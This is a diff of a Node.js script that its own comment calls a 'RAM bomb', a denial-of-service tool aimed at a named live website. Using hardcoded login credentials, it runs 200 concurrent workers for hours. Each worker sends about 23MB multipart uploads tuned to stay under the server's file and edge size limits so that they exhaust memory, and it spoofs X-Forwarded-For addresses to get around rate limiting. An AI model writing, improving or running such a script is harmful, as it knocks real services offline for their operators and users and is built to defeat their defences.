@@ -1,11 +1,11 @@
 #!/usr/bin/env node
-// upload fill: POST /contributions 5x10MB proofFiles -> multer memoryStorage (RAM) + disk
+// RAM bomb: POST /api/me/contributions 2x10MB files + 3MB pad -> multer memoryStorage (~23MB/request)
 // usage: node fill.mjs [-c conc] [-z dur]
 import https from 'node:https';
 import crypto from 'node:crypto';
 
 const args = process.argv.slice(2);
-let conc = 300;
+let conc = 200;
 let dur = 19800;
 for (let i = 0; i < args.length; i++) {
   if (args[i] === '-c') conc = parseInt(args[++i], 10);
@@ -14,6 +14,7 @@ for (let i = 0; i < args.length; i++) {
 
 const EMAIL = 'hafidzserang3@bx.id';
 const PASS = 'SerangDong2026!!';
+const CASE = '88620f78-583e-4c69-b4ad-b7c423da0b27';
 let token = '';
 let cookie = '';
 
@@ -22,94 +23,118 @@ function login() {
     const body = JSON.stringify({ email: EMAIL, password: PASS });
     const req = https.request({
       host: 'sampaimana.hallojanu.me', path: '/api/auth/login', method: 'POST',
-      headers: { 'Content-Type': 'application/json', 'Content-Length': Buffer.byteLength(body), 'User-Agent': 'Mozilla/5.0' },
+      headers: { 'Content-Type': 'application/json', 'Content-Length': Buffer.byteLength(body), 'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36' },
     }, (res) => {
       let data = '';
       res.on('data', (c) => { data += c; });
       res.on('end', () => {
-        try {
-          const d = JSON.parse(data);
-          if (d.data && d.data.accessToken) token = d.data.accessToken;
-          const sc = res.headers['set-cookie'];
-          if (sc) cookie = sc.map((c) => c.split(';')[0]).join('; ');
-        } catch {}
+        try { const d = JSON.parse(data); if (d.data && d.data.accessToken) token = d.data.accessToken; } catch {}
+        const sc = res.headers['set-cookie'];
+        if (sc) cookie = sc.map((c) => c.split(';')[0]).join('; ');
         resolve();
       });
     });
     req.on('error', () => resolve());
-    req.write(body);
-    req.end();
+    req.write(body); req.end();
   });
 }
 
-await login();
-setInterval(login, 300000).unref();
-
-const CASE_ID = '88620f78-583e-4c69-b4ad-b7c423da0b27';
-const FILE_SIZE = 10 * 1024 * 1024;
-
-function makeFile() {
-  const buf = Buffer.alloc(FILE_SIZE);
-  buf.write('\xff\xd8\xff\xe0', 0, 'binary');
-  for (let i = 4; i < FILE_SIZE; i += 65536) {
-    crypto.randomFillSync(buf, i, Math.min(65536, FILE_SIZE - i));
-  }
-  return buf;
+function randIP() {
+  return `${1 + (Math.random() * 223 | 0)}.${Math.random() * 256 | 0}.${Math.random() * 256 | 0}.${1 + (Math.random() * 254 | 0)}`;
 }
 
-const t0 = Date.now();
-const deadline = t0 + dur * 1000;
-let ok = 0, err = 0, bytes = 0;
-
-setInterval(() => {
-  const s = (Date.now() - t0) / 1000;
-  console.log(`[${s.toFixed(0).padStart(5)}s] total=${ok + err} rps=${(ok / s).toFixed(1)} ok=${ok} err=${err} gb=${(bytes / 1073741824).toFixed(2)}`);
-}, 5000).unref();
-
-function one() {
+function upload() {
   return new Promise((resolve) => {
-    const boundary = '----bx' + crypto.randomBytes(16).toString('hex');
+    const bd = '----bx' + crypto.randomBytes(16).toString('hex');
     const parts = [];
-    parts.push(Buffer.from(`--${boundary}\r\nContent-Disposition: form-data; name="caseId"\r\n\r\n${CASE_ID}\r\n`));
-    parts.push(Buffer.from(`--${boundary}\r\nContent-Disposition: form-data; name="description"\r\n\r\n${'x'.repeat(200)}\r\n`));
-    for (let i = 0; i < 5; i++) {
-      const f = makeFile();
-      bytes += f.length;
-      parts.push(Buffer.from(`--${boundary}\r\nContent-Disposition: form-data; name="proofFiles"; filename="bukti${i}.jpg"\r\nContent-Type: image/jpeg\r\n\r\n`));
+    parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="caseId"\r\n\r\n${CASE}\r\n`));
+    parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="description"\r\n\r\n${'x'.repeat(40)}\r\n`));
+    // 2 files x 10MB (each <= multer 10MB/file limit)
+    for (let i = 0; i < 2; i++) {
+      const f = Buffer.alloc(10 * 1024 * 1024);
+      f.write('\xff\xd8\xff\xe0', 0, 'binary');
+      crypto.randomFillSync(f, 4, f.length - 4);
+      parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="proofFiles"; filename="p${i}.jpg"\r\nContent-Type: image/jpeg\r\n\r\n`));
       parts.push(f);
       parts.push(Buffer.from('\r\n'));
     }
-    parts.push(Buffer.from(`--${boundary}--\r\n`));
+    // 3MB ignored pad field -> total body ~23MB (under ~24MB edge limit)
+    const pad = Buffer.alloc(3 * 1024 * 1024, 0x78);
+    parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="extra"\r\n\r\n`));
+    parts.push(pad);
+    parts.push(Buffer.from('\r\n'));
+    parts.push(Buffer.from(`--${bd}--\r\n`));
     const body = Buffer.concat(parts);
     const req = https.request({
-      host: 'sampaimana.hallojanu.me',
-      path: '/api/contributions',
-      method: 'POST',
+      host: 'sampaimana.hallojanu.me', path: '/api/me/contributions', method: 'POST',
       headers: {
         'Authorization': `Bearer ${token}`,
         ...(cookie ? { Cookie: cookie } : {}),
-        'Content-Type': `multipart/form-data; boundary=${boundary}`,
+        'Content-Type': `multipart/form-data; boundary=${bd}`,
         'Content-Length': body.length,
-        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
+        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36',
+        'X-Forwarded-For': randIP(),
         Connection: 'close',
       },
     }, (res) => {
       res.on('data', () => {});
-      res.on('end', () => { ok++; resolve(); });
-      res.on('error', () => { ok++; resolve(); });
+      res.on('end', () => resolve());
     });
-    req.on('error', () => { err++; resolve(); });
-    req.write(body);
-    req.end();
+    req.on('error', () => resolve());
+    req.write(body); req.end();
   });
 }
 
+let ok = 0, err = 0, rl = 0;
+const deadline = Date.now() + dur * 1000;
+
 async function worker() {
-  while (Date.now() < deadline) await one();
+  while (Date.now() < deadline) {
+    const code = await new Promise((resolve) => {
+      const bd = '----bx' + crypto.randomBytes(16).toString('hex');
+      const parts = [];
+      parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="caseId"\r\n\r\n${CASE}\r\n`));
+      parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="description"\r\n\r\n${'x'.repeat(40)}\r\n`));
+      for (let i = 0; i < 2; i++) {
+        const f = Buffer.alloc(10 * 1024 * 1024);
+        f.write('\xff\xd8\xff\xe0', 0, 'binary');
+        crypto.randomFillSync(f, 4, f.length - 4);
+        parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="proofFiles"; filename="p${i}.jpg"\r\nContent-Type: image/jpeg\r\n\r\n`));
+        parts.push(f); parts.push(Buffer.from('\r\n'));
+      }
+      const pad = Buffer.alloc(3 * 1024 * 1024, 0x78);
+      parts.push(Buffer.from(`--${bd}\r\nContent-Disposition: form-data; name="extra"\r\n\r\n`));
+      parts.push(pad); parts.push(Buffer.from('\r\n'));
+      parts.push(Buffer.from(`--${bd}--\r\n`));
+      const body = Buffer.concat(parts);
+      const req = https.request({
+        host: 'sampaimana.hallojanu.me', path: '/api/me/contributions', method: 'POST',
+        headers: {
+          'Authorization': `Bearer ${token}`,
+          ...(cookie ? { Cookie: cookie } : {}),
+          'Content-Type': `multipart/form-data; boundary=${bd}`,
+          'Content-Length': body.length,
+          'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36',
+          'X-Forwarded-For': randIP(),
+          Connection: 'close',
+        },
+      }, (res) => {
+        res.on('data', () => {});
+        res.on('end', () => {
+          if (res.statusCode === 429) { rl++; ok++; } else { ok++; }
+          resolve();
+        });
+      });
+      req.on('error', () => { err++; resolve(); });
+      req.write(body); req.end();
+    });
+  }
 }
 
-console.log(`fill conc=${conc} dur=${dur}s`);
+console.log(`fill conc=${conc} dur=${dur}s path=/api/me/contributions 2x10MB+3MBpad`);
+await login();
+setInterval(login, 240000).unref();
 const ws = [];
 for (let i = 0; i < conc; i++) ws.push(worker());
 await Promise.allSettled(ws);
-console.log(`done ok=${ok} err=${err}`);
+console.log(`done ok=${ok} err=${err} rl=${rl}`);
